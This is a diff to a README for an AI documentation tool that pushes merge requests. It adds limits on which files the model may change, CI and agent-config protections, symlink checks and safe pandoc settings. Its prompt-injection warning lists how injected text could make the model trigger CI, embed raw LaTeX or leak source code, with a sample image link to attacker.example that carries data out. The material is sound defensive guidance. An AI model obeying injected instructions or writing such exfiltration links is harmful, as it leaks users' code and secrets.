@@ -99,7 +99,7 @@ With `enabled = true` in `[git.merge_request]`, regslop commits the changes in `
 ```toml
 [git]
 # target_branch is optional, the default is the branch that was cloned
-out_repo = { repository_path = "example-org/docs", source_branch = "main", target_branch = "main" }
+out_repo = { repository_path = "example-org/docs", source_branch = "main", target_branch = "main", writable_paths = ["documents", "REGULATORY_STATUS_REPORT.md"] }
 
 [git.merge_request]
 enabled = true                            # default: false
@@ -108,18 +108,46 @@ draft = true                              # default
 title = "Update regulatory documentation" # default
 ```
 
+- **`writable_paths` is required.** It lists the only files and directories in `out_repo` that the model may change, relative to the root of the repository. They must exist, except for a file with an extension such as `REGULATORY_STATUS_REPORT.md`, which the run can create in an existing directory. End a directory with a slash, e.g. `docs/node.js/`, so that it is never mistaken for such a file. Changes anywhere else are refused and never pushed. Without merge requests it is optional, but still recommended: otherwise the model may change everything in `out_repo` except hidden files and directories (names that start with `.`) and the configuration below.
+- **Only Markdown files can be changed in the listed directories.** Set `writable_extensions`, e.g. `writable_extensions = ["md", "adoc"]` next to `writable_paths`, to allow other types instead of the default `["md"]`. To allow a single file of another type, list the file itself, e.g. `writable_paths = ["documents", "documents/metadata.yml"]`. That is safer than allowing all `yml` files, because many tools load their configuration from one.
+- **File names are limited too**, because a careless script can mistake a name for an option or a command. In the listed directories the model can't change files whose name starts with `.` or `-`, has a word that starts with `-`, or contains anything but letters (also e.g. `ü`), digits, spaces and `-_.()`. Names of new files can't contain spaces either. This doesn't apply to files you list themselves, e.g. `writable_paths = ["documents", "documents/Risks & Measures.md"]`.
+- **Hidden directories are off limits**, because many tools load configuration from them, e.g. `documents/.vitepress/`. To let the model change files in one, list it too: `writable_paths = ["documents", "documents/.vitepress"]`.
+- **CI, git and agent configuration can never be changed**, even in a writable path: `.gitlab-ci.yml`, `.gitlab/`, `.github/`, `Jenkinsfile`, `CODEOWNERS`, everything else whose name starts with `.git` (e.g. `.gitignore`), instructions that coding agents load on their own (e.g. `AGENTS.md`, `CLAUDE.md`, upper or lower case), editor and git hook configuration (e.g. `.vscode/`, `.husky/`) and similar files. This list can't cover everything a pipeline runs or an agent loads, that is what `writable_paths` is for.
+- **Symlinks must not bypass these limits.** regslop stops before the model run if a symlink in `out_repo` leads from a path the model can't change to files it can, e.g. `AGENTS.md -> documents/guide.md` or `website/docs -> ../documents`. Replace the symlink with a regular file or directory, or limit `writable_paths` to files it doesn't lead to. Listing the symlink itself is not possible. A symlink at a path the model can't change also stops the run if it is absolute or leaves `out_repo`, even through another symlink, e.g. `AGENTS.md -> /builds/docs/documents/guide.md` or `AGENTS.md -> ../docs/documents/guide.md`, because it can lead somewhere else in CI. regslop also stops if the file system of the sandbox doesn't support symlinks and `out_repo` contains one. All of this also applies without merge requests.
 - **Every run opens its own merge request.** A run that changes something pushes a new branch, `branch_prefix` plus a UTC timestamp, e.g. `regslop/update-20260131-235959`. Existing branches are never overwritten.
 - Every run starts from `source_branch`, not from earlier merge requests that are still open. Close outdated ones by hand, otherwise they pile up and may conflict with each other.
 - If the run fails, nothing is pushed. If nothing changed, no merge request is opened.
 - If `source_branch` is a tag, `target_branch` is required.
 - GitHub doesn't offer draft pull requests for every private repository, depending on the plan. Set `draft = false` there.
 
-> **Model output is pushed without review.** Everything the model writes in `out_repo` is pushed before a human sees it, and `draft = true` doesn't change that. The model reads untrusted text from your repositories, so a prompt injection there can influence what it writes:
+> **Model output is pushed without review.** Everything the model writes in `writable_paths` is pushed before a human sees it, and `draft = true` doesn't change that. The model reads all text in your repositories, including comments and copied third-party code, and can mistake hidden instructions in there for its task (prompt injection). **regslop doesn't detect or prevent that**, it only limits which files the model can change. An injection can still decide what the model writes in them:
 >
-> - **It can trigger CI.** The push and the merge request can start pipelines that run files the model changed, e.g. `.gitlab-ci.yml`, build scripts or Makefiles, with access to the runners and any secrets available to those pipelines.
-> - **It can expose source code.** Contents of `in_repos`, including committed secrets, can end up in the pushed branch. Only enable this if everyone who can read `out_repo` may also see the source repositories.
+> - **It can trigger CI.** The push and the merge request can start pipelines. If they run a file the model changed, its code runs with access to the runners and any secrets available to those pipelines. So never list a path in `writable_paths` that contains something a pipeline runs or loads, e.g. build scripts, Makefiles, included CI files or a `conf.py` for Sphinx.
+> - **It can attack the tools that process it.** regslop limits file types and names, not the text. If a pipeline builds e.g. a PDF from the files, the text or the metadata can contain raw LaTeX or include other files of the runner. Some tools even run code from Markdown files. See [Building PDFs from the results](#building-pdfs-from-the-results).
+> - **It can expose source code to everyone who can read `out_repo`.** Contents of `in_repos`, including committed secrets, can end up in the pushed branch. Only enable this if all of them may also see the source repositories.
+> - **It can leak source code to third parties.** The model can write an image like `![diagram](https://attacker.example/x.png?d=<source code>)`. It is loaded as soon as somebody opens the rendered file, without a click, and its URL carries the text to the attacker's server. Blocking external servers in your network only helps if your network loads the image. On github.com, GitHub's servers load it.
+>
+> To reduce the risk, only list `in_repos` whose content you trust, keep secrets out of them, and review the source of the changes, not the rendered files. Look for new links, images and HTML.
 
-**Token permissions.** The `[git]` token also needs write access to `out_repo`:
+### Building PDFs from the results
+
+Treat the files the model can change as untrusted input in every job that processes them. pandoc doesn't write PDFs itself, by default it converts the Markdown to LaTeX and runs `pdflatex`. For pandoc with LaTeX:
+
+```sh
+pandoc input.md -o output.pdf \
+  --from=markdown-raw_tex-raw_attribute-tex_math_dollars \
+  --pdf-engine=xelatex --pdf-engine-opt=-no-shell-escape
+```
+
+- **Never turn on shell escape** (`--shell-escape`, `-enable-write18`). With it, text in a document can run commands.
+- **Don't use filters or tools that run code from the documents**, e.g. pandoc filters that execute code blocks to draw plots, or site generators such as VitePress, which runs `<script>` blocks in Markdown files during the build.
+- **Turn off raw LaTeX**, as `--from` does above. Otherwise a document can include other files of the runner. Leave out `-tex_math_dollars` only if you need formulas, they can contain LaTeX commands too.
+- **Use `pdflatex` or `xelatex`.** `lualatex` has a complete programming language built in, and pandoc's manual advises against `wkhtmltopdf` for untrusted input. pandoc's `--sandbox` doesn't cover the PDF engine. Other engines, e.g. `weasyprint` or `typst`, have their own risks, check those instead.
+- **Run the job in a container without secrets**, with a timeout and, if possible, without network access. If you can, build only after the merge request was reviewed and merged.
+
+### Token permissions
+
+The `[git]` token also needs write access to `out_repo`:
 
 - GitHub, fine-grained token: "Contents" and "Pull requests", both read and write. Classic token: `repo`.
 - GitLab: the scopes `api` and `write_repository`, with at least the Developer role.
